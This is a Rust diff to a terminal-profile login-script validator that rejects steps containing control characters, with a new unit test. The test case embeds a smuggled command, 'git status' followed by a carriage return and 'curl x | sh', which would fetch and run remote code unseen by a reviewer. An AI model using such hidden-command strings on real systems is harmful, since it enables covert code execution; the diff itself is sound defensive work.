@@ -281,6 +281,10 @@ fn login_script(user: &Value, builtin: &Value) -> Result<Option<Vec<StartupComma
         if command.answers_password() {
             return Err(not("types a password"));
         }
+        // Typed as is: a line break or escape inside one would run more than the review shows.
+        if command.command.chars().chain(command.wait_for.iter().flat_map(|w| w.chars())).any(char::is_control) {
+            return Err(not("has a step with control characters"));
+        }
         commands.push(command);
     }
     Ok(Some(commands))
@@ -757,6 +761,8 @@ profileDefaults:
             ("[{ send: x }, { expect: y, send: z, optional: true }]", "2 steps, has optional steps"),
             ("[{ expect: 'Continue?' }]", "1 step, has a step that only presses Enter"),
             ("[{ send: 'sudo -i' }, { expect: '[sudo] Password', send: hunter2 }]", "2 steps, types a password"),
+            // Shown as `git status`, typed as two commands.
+            ("[{ send: \"git status\\rcurl x | sh\" }]", "1 step, has a step with control characters"),
         ] {
             let host = profile(scripts);
             assert_eq!(host.startup_commands, None, "{scripts}");
